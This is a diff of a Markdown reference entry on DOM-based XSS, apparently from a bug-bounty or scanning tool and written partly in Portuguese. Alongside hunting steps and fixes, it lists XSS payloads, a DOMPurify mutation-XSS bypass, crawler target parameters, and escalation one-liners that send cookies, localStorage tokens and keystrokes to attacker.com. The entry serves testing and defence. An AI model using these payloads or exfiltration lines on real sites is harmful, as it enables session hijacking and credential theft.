@@ -10,9 +10,11 @@ vrt_id: "cross_site_scripting_xss.dom_based"
 ---
 
 ## Summary
+
 Dangerous DOM sink functions (innerHTML, eval, document.write) detected in JavaScript source code indicate potential DOM-based XSS vulnerabilities when user-controlled data flows into these sinks.
 
 ## Description
+
 DOM-based XSS occurs when client-side JavaScript writes user-controlled data to dangerous sinks without sanitization. Common dangerous sinks include:
 
 - element.innerHTML / element.outerHTML -- injects parsed HTML
@@ -24,6 +26,7 @@ DOM-based XSS occurs when client-side JavaScript writes user-controlled data to 
 When data from sources like location.hash, location.search, document.referrer, postMessage, or URL fragments flows into these sinks without encoding, attackers can inject and execute arbitrary JavaScript.
 
 ## Impact
+
 - Session hijacking via cookie theft
 - Account takeover through credential harvesting
 - Defacement of the application interface
@@ -31,7 +34,9 @@ When data from sources like location.hash, location.search, document.referrer, p
 - Keystroke logging and form data exfiltration
 
 ## Payloads and Bypasses
+
 Payloads para DOM XSS via diferentes sinks:
+
 ```javascript
 // innerHTML/outerHTML
 element.innerHTML = location.hash.slice(1);
@@ -68,6 +73,7 @@ window.addEventListener('message', function(e) {
 ```
 
 Sources controladas pelo atacante:
+
 ```javascript
 // URL-based sources
 location.hash          // #payload (nao enviado ao servidor)
@@ -87,6 +93,7 @@ Web Storage            // localStorage / sessionStorage (se atacante controlou a
 ```
 
 Bypass de DOMPurify e sanitizadores:
+
 ```html
 <!-- mXSS (mutation XSS) -- DOMPurify < 2.5.0 / < 3.1.3 (CVE-2024-47875) -->
 <form><math><mtext></form><form><mglyph><style></math><img src onerror=alert(1)>
@@ -100,6 +107,7 @@ __proto__.source = '<img src=x onerror=alert(1)>'
 ```
 
 Payloads especificos por contexto DOM:
+
 ```javascript
 // Context: innerHTML com encoding bypass
 <img src=x onerror=alert(1)>
@@ -134,6 +142,7 @@ data:text/html,<script>alert(1)</script>
 ```
 
 ## Target Context (Crawler Hints)
+
 - **Parameters:** `q`, `search`, `query`, `redirect`, `url`, `callback`, `next`, `return`, `goto`, `msg`, `message`, `error`, `template`, `content`, `html`
 - **Paths:** `/search`, `/redirect`, `/callback`, `/oauth/callback`, `/login`, `/error`, `/404`, `/share`, `/embed`, `/preview`, `/#/`
 
@@ -149,6 +158,7 @@ data:text/html,<script>alert(1)</script>
 | CVE-2024-4367 | Mozilla PDF.js | 2024 | XSS via rendering de fonte em PDF -- sink eval em processamento de glyph, afeta Firefox e qualquer app usando PDF.js | Arbitrary JS execution |
 
 ## Escalation Techniques
+
 - **Session hijacking:** se `HttpOnly` nao esta setado nos cookies de sessao, extrair via `document.cookie` e enviar para servidor do atacante -- `new Image().src='https://attacker.com/steal?c='+document.cookie`.
 - **Token theft de localStorage/sessionStorage:** SPAs frequentemente armazenam JWT ou access tokens em Web Storage -- DOM XSS permite `fetch('https://attacker.com/steal?t='+localStorage.getItem('token'))`.
 - **Keylogging e credential harvesting:** injetar event listener via DOM XSS para capturar keystrokes em campos de login -- `document.addEventListener('keypress', e => fetch('https://attacker.com/log?k='+e.key))`.
@@ -157,6 +167,7 @@ data:text/html,<script>alert(1)</script>
 - **Worm XSS:** em contextos stored, o payload pode se auto-propagar (ex.: injetar em perfil que e renderizado para outros usuarios via innerHTML, cada visualizacao propaga a infeccao).
 
 ## Hunting Methodology
+
 1. Obter todos os JS bundles da aplicacao (incluindo lazy-loaded chunks) -- usar o modulo JsAnalyzer ou ferramentas como `linkfinder`, `getJS`.
 2. Buscar por sinks perigosos no codigo-fonte: `innerHTML`, `outerHTML`, `document.write`, `eval`, `Function(`, `setTimeout(` com string, `setInterval(` com string, `location.href =`, `location.assign(`, `$.html(`, `$.append(`, `v-html`.
 3. Para cada sink encontrado, rastrear o fluxo de dados (taint tracking manual): identificar se algum source controlavel pelo atacante (`location.hash`, `location.search`, `postMessage`, `document.referrer`, `window.name`) alcanca o sink sem sanitizacao.
@@ -167,6 +178,7 @@ data:text/html,<script>alert(1)</script>
 8. Verificar source maps (`.map` files) -- se disponiveis, facilitam enormemente o taint tracking e identificacao de fluxos source-to-sink.
 
 ## False Positive Indicators
+
 - Sink alimentado por string literal/hardcoded (ex.: `el.innerHTML = "<div class='wrapper'>"`): nao e exploitavel pois nao ha input do usuario.
 - eval() usado internamente pelo framework para template compilation (Angular, Vue): pattern conhecido e seguro no contexto do framework.
 - document.write usado em scripts de analytics/tracking carregados de CDN confiavel: nao aceita input do usuario.
@@ -176,6 +188,7 @@ data:text/html,<script>alert(1)</script>
 - Framework com auto-escaping habilitado (React JSX `{}`, Vue `{{ }}`, Angular template binding) -- excecao: `dangerouslySetInnerHTML`, `v-html`, `[innerHTML]`.
 
 ## Recommendation
+
 1. Substituir `innerHTML` por `textContent` para insercao de texto puro -- elimina parsing de HTML.
 2. Usar DOMPurify (versao mais recente) para todo HTML que precisa ser renderizado dinamicamente -- configurar `ALLOWED_TAGS` e `ALLOWED_ATTR` restritivos.
 3. Eliminar `eval()`, `Function()`, `setTimeout(string)` e `setInterval(string)` -- usar `JSON.parse()` para dados e funcoes nomeadas para callbacks.
